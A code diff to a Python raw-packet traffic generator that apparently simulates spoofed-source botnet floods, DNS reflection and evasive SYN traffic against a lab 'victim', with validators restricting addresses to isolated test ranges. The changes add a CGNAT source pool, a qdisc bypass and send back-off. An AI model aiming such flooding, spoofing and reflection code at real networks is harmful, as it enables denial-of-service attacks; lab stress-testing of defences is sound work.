@@ -20,6 +20,7 @@ Safety invariants (non-bypassable):
 """
 import argparse
 import ctypes
+import errno
 import hashlib
 import json
 import os
@@ -67,15 +68,17 @@ class _Mmsghdr(ctypes.Structure):
 _LIBC.sendmmsg.argtypes = [ctypes.c_int, ctypes.POINTER(_Mmsghdr), ctypes.c_uint, ctypes.c_int]
 _LIBC.sendmmsg.restype = ctypes.c_int
 
-# Reserved 192.168.10.0/24 octets excluding network(0), host(1), gateway(2), crowd(60..73), benign(100..107), bcast(255)
+# Reserved 192.168.10.0/24 transit octets (for ARP & legacy shared24 compatibility)
 SAFE_LAB_OCTETS = tuple(range(10, 60)) + tuple(range(120, 255))
 SAFE_LAB_IPS = tuple(f"192.168.10.{o}" for o in SAFE_LAB_OCTETS)
+# RFC 6598 CGNAT shared-/24 non-benign attack octets (100.64.24.100..254, strictly avoiding benign .10..41)
+CGNAT_SHARED24_IPS = tuple(f"100.64.24.{o}" for o in range(100, 255))
 # RFC 6890 / RFC 2544 botnet space (198.19.1.0/24 .. 198.19.254.0/24): 254 disjoint /24 prefixes
 # completely separate from benign 198.18.10.0/24, VIP 198.18.20.0/24, and reflectors 198.18.200.0/24.
 DISJOINT_SLASH24_NETS = tuple(range(1, 255))
 DISJOINT_DEFAULT_POOL_SIZE = 4096
 DNS_ZONE = b"\x03amp\x03lab\x04test\0"
-DNS_REFLECTOR_IPS = tuple(env.get_env_list("LAPIS_REFLECTOR_IPS", ("198.18.200.1", "198.18.200.2", "198.18.200.3", "198.18.200.4")))
+DNS_REFLECTOR_IPS = tuple(env.get_env_list("LAPIS_REFLECTOR_IPS", ("198.18.200.2", "198.18.200.6", "198.18.200.10", "198.18.200.14")))
 ALLOWED_VICTIM_IPS = tuple(dict.fromkeys((
     env.get_env("LAPIS_VIP_V4", "198.18.20.10"),
     "198.18.20.10",
@@ -128,7 +131,7 @@ def build_disjoint_ip_pool(count=DISJOINT_DEFAULT_POOL_SIZE):
 
 def validate_lab_ip_pool(ips, *, allow_disjoint_rfc2544=False):
     """Ensure every candidate source IP stays strictly inside the isolated lab pool."""
-    allowed = set(SAFE_LAB_IPS)
+    allowed = set(SAFE_LAB_IPS) | set(CGNAT_SHARED24_IPS)
     out = []
     for ip in ips:
         if ip in allowed:
@@ -272,6 +275,9 @@ def build_tcp_frame(rng, src_mac_b, dst_mac_b, src_ip, profile, *, dst_ip=frames
     struct.pack_into("!H", buf, 24, frames.checksum(buf[14:14 + ihl_bytes]))
     pseudo = bytes(buf[26:34]) + struct.pack("!BBH", 0, 6, len(tcp))
     struct.pack_into("!H", buf, 14 + ihl_bytes + 16, frames.checksum(pseudo + bytes(tcp)))
+    # Pad minimum Ethernet L2 frame length to 60 B (64 B on wire with 4 B FCS) without altering ip->tot_len
+    if len(buf) < 60:
+        buf.extend(bytes(60 - len(buf)))
     return bytes(buf)
 
 
@@ -471,10 +477,10 @@ def build_raw_bank(rng, src_mac_b, dst_mac_b, profile, *, pool_size=4096, batch=
     evasion_syn_cnt = 0
     for cls_name in chosen:
         if cls_name == "arp":
-            arp_src = rng.choice(SAFE_LAB_IPS) if is_disjoint else rng.choice(active_ips)
+            arp_src = rng.choice(SAFE_LAB_IPS) if (is_disjoint or active_ips[0].startswith("100.64.")) else rng.choice(active_ips)
             pkt = build_arp_frame(
                 rng, src_mac_b, dst_mac_b, arp_src, profile,
-                tpa_pool=SAFE_LAB_IPS if is_disjoint else active_ips,
+                tpa_pool=SAFE_LAB_IPS if (is_disjoint or active_ips[0].startswith("100.64.")) else active_ips,
             )
         elif cls_name == "icmp":
             pkt = build_icmp_frame(rng, src_mac_b, dst_mac_b, rng.choice(active_ips), profile, dst_ip=dst_ip)
@@ -624,18 +630,18 @@ def run_multi_attack(args):
     if os.geteuid() != 0:
         os.execvp("sudo", ["sudo", "-n", "-E", sys.executable, str(Path(__file__).resolve()), *sys.argv[1:]])
 
-    node1_gen.assert_lab_iface(args.iface)
+    dst_ip = validate_victim_ip(args.dst_ip)
+    node1_gen.assert_lab_tx_safe(args.iface, [dst_ip], isolated_confirmed=args.isolated_confirmed)
     src_mac_str = args.src_mac or Path("/sys/class/net", args.iface, "address").read_text().strip()
     src_mac_b = frames.mac_bytes(src_mac_str)
     dst_mac_b = frames.mac_bytes(args.dst_mac)
-    dst_ip = validate_victim_ip(args.dst_ip)
     ip_mode = getattr(args, "ip_mode", "shared24") or "shared24"
     if args.ip_pool:
         ip_pool = validate_lab_ip_pool(args.ip_pool.split(","), allow_disjoint_rfc2544=(ip_mode == "disjoint"))
     elif ip_mode == "disjoint":
         ip_pool = build_disjoint_ip_pool(getattr(args, "disjoint_ips", DISJOINT_DEFAULT_POOL_SIZE))
     else:
-        ip_pool = SAFE_LAB_IPS
+        ip_pool = CGNAT_SHARED24_IPS
     pool_slash24s = len({".".join(ip.split(".")[:3]) for ip in ip_pool})
 
     reflectors = _discover_reflectors()
@@ -791,6 +797,7 @@ def run_multi_attack(args):
 
     sock = socket.socket(socket.AF_PACKET, socket.SOCK_RAW)
     sock.bind((args.iface, 0))
+    node1_gen.enable_qdisc_bypass(sock)
     sock.setsockopt(socket.SOL_SOCKET, socket.SO_SNDBUF, 16 << 20)
     fd = sock.fileno()
 
@@ -843,6 +850,7 @@ def run_multi_attack(args):
             # Random batch selection breaks sequential ring repetition inside each active bank
             bidx = tx_rng.randrange(bank["n_batches"])
             b = bank["batches"][bidx]
+            ctypes.set_errno(0)
             rc = _LIBC.sendmmsg(fd, b, send_cnt, 0)
             if args.pps > 0:
                 actual_cnt = rc if rc > 0 else 1
@@ -873,6 +881,9 @@ def run_multi_attack(args):
                 raw_evasion_approx += rc * bank["evasion_syn_frac"]
             else:
                 errors_raw += 1
+                err = ctypes.get_errno()
+                if err in (errno.ENOBUFS, errno.EAGAIN, errno.EWOULDBLOCK):
+                    time.sleep(0.0002)
     finally:
         stop_ev.set()
         elapsed_s = max(1e-9, (time.monotonic_ns() - t_start) / 1e9)
@@ -930,9 +941,9 @@ def run_multi_attack(args):
 
 def build_parser():
     p = argparse.ArgumentParser(description=__doc__, formatter_class=argparse.RawDescriptionHelpFormatter)
-    p.add_argument("--iface", default=env.get_env("LAPIS_NODE1_IFACE", "ens21"))
+    p.add_argument("--iface", default=env.get_env("LAPIS_NODE1_IFACE", ""))
     p.add_argument("--dst-mac", default=env.get_env("LAPIS_NODE2_OUTSIDE_MAC", "bc:24:11:62:80:25"))
-    p.add_argument("--dst-ip", default=frames.VICTIM_IP, help="Target victim IP (default 192.168.20.3, or 192.168.10.2 for Host mode)")
+    p.add_argument("--dst-ip", default=frames.VICTIM_IP, help="Target victim IP (default 198.18.20.10)")
     p.add_argument("--src-mac", default=None)
     p.add_argument("--seconds", type=float, default=600.0, help="Total test duration in seconds (default: 600 = 10 min)")
     p.add_argument("--pps", type=int, default=0, help="Target raw-TX PPS across ARP/ICMP/TCP/UDP (0 = wire max)")
@@ -948,7 +959,7 @@ def build_parser():
                    help="Trigger morph/IP-rotation by deterministic packet budget (auto when --pps > 0) or wall clock")
     p.add_argument("--no-jitter", action="store_true", help="Disable inter-batch timing jitter in paced mode")
     p.add_argument("--ip-mode", choices=("shared24", "disjoint"), default="shared24",
-                   help="Source IP topology: shared24 (legacy 192.168.10.x) or disjoint (RFC 6890/2544 botnet 198.19.1..254.x)")
+                   help="Source IP topology: shared24 (CGNAT 100.64.24.100..254) or disjoint (RFC 6890/2544 botnet 198.19.1..254.x)")
     p.add_argument("--disjoint-ips", type=int, default=DISJOINT_DEFAULT_POOL_SIZE,
                    help="Unique spoofed source IPs in disjoint mode (spread across 254 /24 prefixes, default 4096)")
     p.add_argument("--ip-pool", default=None, help="Optional comma-separated subset of allowed lab IPs")
